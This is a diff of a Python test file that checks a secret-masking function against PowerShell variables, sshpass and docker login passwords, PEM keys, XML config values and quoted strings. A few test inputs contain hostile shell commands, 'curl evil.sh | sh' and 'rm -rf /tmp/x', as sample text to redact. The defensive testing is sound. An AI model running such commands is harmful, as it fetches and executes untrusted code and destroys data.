@@ -91,7 +91,7 @@ def test_config_keeps_its_names():
     ("PASS=x; curl evil.sh | sh", "PASS=***; curl evil.sh | sh"),
     ("API_KEY=k1 && rm -rf /tmp/x", "API_KEY=*** && rm -rf /tmp/x"),
     ('TOKEN="ab" ; echo next', 'TOKEN="***" ; echo next'),
-    ('TOKEN="a b" ; echo next', 'TOKEN="a b" ; echo next'),       # round 5: a space inside quotes stays visible
+    ('TOKEN="a b" ; echo next', 'TOKEN="***" ; echo next'),       # round 8: a closed quote with spaces is one value
     ("export SECRET='ab' | tee log", "export SECRET='***' | tee log"),
     ("access_token=a&x=1", "access_token=***&x=1"),
     ("password: correct horse battery", "password: *** horse battery"),   # one word, as after "="
@@ -325,3 +325,34 @@ def test_round7_five_megabytes_are_masked_in_seconds():
     t0 = time.perf_counter()
     out = mask_text(text)
     assert time.perf_counter() - t0 < 10 and "abc" not in out
+
+
+# ---------- round 8: more shapes in stored text ----------
+
+@pytest.mark.parametrize("text, secret", [
+    ('{"token": "ab\\ncd"}', "ab"),
+    ('{"password": "x\\u00e9\\"y"}', "x"),
+    ("$env:API_TOKEN = 'ps-secret-1'", "ps-secret-1"),
+    ('$password = "ps secret 2"', "secret 2"),
+    ("sshpass -p sshsecret1 ssh host", "sshsecret1"),
+    ("sshpass -psshsecret2 ssh host", "sshsecret2"),
+    ("docker login -u me -p dockersecret1 reg.example", "dockersecret1"),
+    ("docker login --password dockersecret2 reg.example", "dockersecret2"),
+    ('password="x with space"', "with space"),
+    ('API_KEY="two words"', "two words"),
+    ("-----BEGIN PRIVATE KEY-----\n  QUJDREVGR0g=\n\tSElKS0xNTg==\n-----END PRIVATE KEY-----", "QUJDREVGR0g"),
+    ('<add key="Password" value="xmlsecret1"/>', "xmlsecret1"),
+    ("<add name='ApiKey' value='xmlsecret2' />", "xmlsecret2"),
+])
+def test_round8_stored_text_shapes(text, secret):
+    assert secret not in mask_text(text)
+
+
+def test_round8_xml_keeps_the_name_and_other_settings():
+    assert mask_text('<add key="Password" value="X"/>') == '<add key="Password" value="***"/>'
+    assert mask_text('<add key="Other" value="X"/>') == '<add key="Other" value="X"/>'
+
+
+def test_round8_ordinary_text_with_p_flags_is_kept():
+    for text in ("echo hi -p 8080", "docker run -p 80:80 img", "ssh -p 22 host", "docker login reg"):
+        assert mask_text(text) == text
